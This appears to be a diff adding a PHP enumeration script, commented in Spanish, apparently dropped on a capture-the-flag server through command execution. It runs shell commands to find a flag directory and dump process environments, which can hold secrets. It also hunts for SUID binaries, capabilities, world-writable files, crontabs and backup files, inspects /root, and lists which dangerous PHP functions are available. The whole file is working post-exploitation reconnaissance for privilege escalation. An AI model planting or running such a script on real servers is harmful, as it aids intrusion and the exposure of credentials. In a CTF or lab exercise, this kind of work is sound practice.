@@ -1,0 +1,140 @@
+<?php
+header("Content-Type: text/plain; charset=UTF-8");
+
+function run($cmd, $timeout = 10) {
+    $full = "timeout {$timeout}s sh -c " . escapeshellarg($cmd) . " 2>&1";
+    $out = shell_exec($full);
+    return ($out === null || trim($out) === '') ? "[Sin resultados]" : $out;
+}
+
+function section($title) {
+    echo "\n" . str_repeat("=", 75) . "\n  " . $title . "\n" . str_repeat("=", 75) . "\n";
+}
+
+$flagdir = null;
+foreach (glob('/flag/*', GLOB_ONLYDIR) as $d) {
+    if (basename($d) !== '.' && basename($d) !== '..') $flagdir = $d;
+}
+
+// ---------------------------------------------------------------------
+section("1. ACLs Y ATRIBUTOS EXTENDIDOS");
+// ---------------------------------------------------------------------
+echo "--- getfacl recursivo sobre /flag ---\n";
+echo run("getfacl -R /flag");
+echo "\n--- getfacl sobre directorio flag objetivo ---\n";
+if ($flagdir) echo run("getfacl -p " . escapeshellarg($flagdir) . " " . escapeshellarg($flagdir . "/flag.txt"));
+echo "\n--- lsattr (atributos ext2/3/4, p.ej. immutable) ---\n";
+echo run("lsattr -R /flag 2>&1");
+echo "\n--- getfattr (xattrs crudos) ---\n";
+echo run("getfattr -R -d -m - /flag 2>&1");
+echo "\n--- Disponibilidad de herramientas ACL ---\n";
+echo run("which getfacl setfacl getfattr lsattr; dpkg -l | grep -i acl");
+
+// ---------------------------------------------------------------------
+section("2. docker-php.conf (nunca leído antes)");
+// ---------------------------------------------------------------------
+echo run("cat -A /opt/src/docker-php.conf 2>&1");
+echo "\n--- ¿Referenciado en algún Include de Apache? ---\n";
+echo run("grep -r 'docker-php' /etc/apache2/ 2>/dev/null");
+
+// ---------------------------------------------------------------------
+section("3. DIFF COMPLETO php.ini vs php.ini.OLD");
+// ---------------------------------------------------------------------
+echo run("diff -u /etc/php/8.2/apache2/php.ini.OLD /etc/php/8.2/apache2/php.ini");
+
+// ---------------------------------------------------------------------
+section("4. SUEXEC Y USUARIOS ALTERNATIVOS EN APACHE");
+// ---------------------------------------------------------------------
+echo "--- ¿mod_suexec cargado? ---\n";
+echo run("apache2ctl -M 2>&1 | grep -i suexec");
+echo "\n--- Directivas SuexecUserGroup / User / Group en toda la config ---\n";
+echo run("grep -rniE 'suexec|^[[:space:]]*(User|Group)[[:space:]]' /etc/apache2/ 2>/dev/null");
+echo "\n--- Binario suexec y sus permisos (si existe) ---\n";
+echo run("ls -la /usr/lib/apache2/suexec* /usr/sbin/suexec* 2>/dev/null");
+
+// ---------------------------------------------------------------------
+section("5. /proc/1 EN PROFUNDIDAD");
+// ---------------------------------------------------------------------
+foreach (['environ','cwd','exe','limits','maps','status','stat','cmdline','mountinfo','oom_score','oom_score_adj'] as $f) {
+    echo "--- /proc/1/$f ---\n";
+    echo run("cat /proc/1/$f 2>&1 | tr '\\0' ' '");
+    echo "\n";
+}
+echo "--- Intento de readlink /proc/1/exe y /proc/1/cwd ---\n";
+echo run("readlink -f /proc/1/exe /proc/1/cwd 2>&1");
+
+// ---------------------------------------------------------------------
+section("6. MAPEO DE NAMESPACES DE USUARIO");
+// ---------------------------------------------------------------------
+echo "--- /proc/self/uid_map y gid_map ---\n";
+echo run("cat /proc/self/uid_map /proc/self/gid_map 2>&1");
+echo "\n--- /proc/1/uid_map y gid_map ---\n";
+echo run("cat /proc/1/uid_map /proc/1/gid_map 2>&1");
+echo "\n--- setgroups ---\n";
+echo run("cat /proc/self/setgroups 2>&1");
+
+// ---------------------------------------------------------------------
+section("7. CAPABILITIES POR FICHERO Y SUID/SGID COMPLETO");
+// ---------------------------------------------------------------------
+echo "--- getcap -r / (puede tardar) ---\n";
+echo run("getcap -r / 2>/dev/null", 20);
+echo "\n--- find SUID/SGID en todo el sistema (excluye pseudo-fs) ---\n";
+echo run("find / -xdev \\( -path /proc -o -path /sys -o -path /dev \\) -prune -o \\( -perm -4000 -o -perm -2000 \\) -type f -print 2>/dev/null | xargs -r ls -la", 20);
+
+// ---------------------------------------------------------------------
+section("8. FICHEROS MUNDIALMENTE ESCRIBIBLES (BARRIDO GLOBAL)");
+// ---------------------------------------------------------------------
+echo run("find / \\( -path /proc -o -path /sys -o -path /dev \\) -prune -o -type f -perm -002 -print 2>/dev/null | xargs -r ls -la", 25);
+echo "\n--- Directorios mundialmente escribibles (globales) ---\n";
+echo run("find / \\( -path /proc -o -path /sys -o -path /dev \\) -prune -o -type d -perm -002 -print 2>/dev/null | xargs -r ls -lad", 25);
+
+// ---------------------------------------------------------------------
+section("9. BACKUPS Y FICHEROS OCULTOS DE EDICIÓN");
+// ---------------------------------------------------------------------
+echo run("find /opt /var/www /etc/apache2 /root /home -xdev \\( -iname '*.swp' -o -iname '*~' -o -iname '*.bak' -o -iname '.git' -o -iname '*.orig' -o -iname '*.old' \\) 2>/dev/null | xargs -r ls -la");
+echo "\n--- Intento de listar /root ---\n";
+echo run("ls -la /root 2>&1");
+echo "\n--- Intento de listar /home ---\n";
+echo run("ls -laR /home 2>&1");
+
+// ---------------------------------------------------------------------
+section("10. CRONTABS DE USUARIO");
+// ---------------------------------------------------------------------
+echo "--- crontab -l (www-data) ---\n";
+echo run("crontab -l 2>&1");
+echo "\n--- /var/spool/cron/crontabs ---\n";
+echo run("ls -la /var/spool/cron/crontabs/ 2>&1; cat /var/spool/cron/crontabs/* 2>&1");
+
+// ---------------------------------------------------------------------
+section("11. .user.ini Y DIRECTIVAS DE AUTOCARGA PHP");
+// ---------------------------------------------------------------------
+echo run("find / -xdev -iname '.user.ini' 2>/dev/null | xargs -r cat");
+echo "\n--- auto_prepend_file / auto_append_file activos ---\n";
+echo "auto_prepend_file: " . ini_get('auto_prepend_file') . "\n";
+echo "auto_append_file: " . ini_get('auto_append_file') . "\n";
+echo "open_basedir: " . ini_get('open_basedir') . "\n";
+echo "disable_functions: " . ini_get('disable_functions') . "\n";
+
+// ---------------------------------------------------------------------
+section("12. EXTENSIONES PHP CARGADAS (COMPLETO)");
+// ---------------------------------------------------------------------
+echo implode("\n", get_loaded_extensions());
+echo "\n\n--- Funciones sensibles disponibles ---\n";
+foreach (['pcntl_fork','posix_setuid','posix_setgid','proc_open','popen','exec','system','passthru','shell_exec'] as $fn) {
+    echo str_pad($fn, 20) . ": " . (function_exists($fn) ? "DISPONIBLE" : "no disponible") . "\n";
+}
+
+// ---------------------------------------------------------------------
+section("13. VARIABLES DE ENTORNO (PROPIAS Y DE PID 1 SI ES LEGIBLE)");
+// ---------------------------------------------------------------------
+echo run("printenv");
+echo "\n--- /proc/1/environ (si accesible) ---\n";
+echo run("cat /proc/1/environ 2>&1 | tr '\\0' '\\n'");
+echo "\n--- /proc/76/environ (master Apache, si accesible) ---\n";
+echo run("cat /proc/76/environ 2>&1 | tr '\\0' '\\n'");
+
+// ---------------------------------------------------------------------
+section("14. RESUMEN");
+// ---------------------------------------------------------------------
+echo "Directorio flag detectado dinámicamente: " . ($flagdir ?: "no encontrado") . "\n";
+echo "Fase 2 de enumeración terminada. No se han modificado archivos ni servicios.\n";
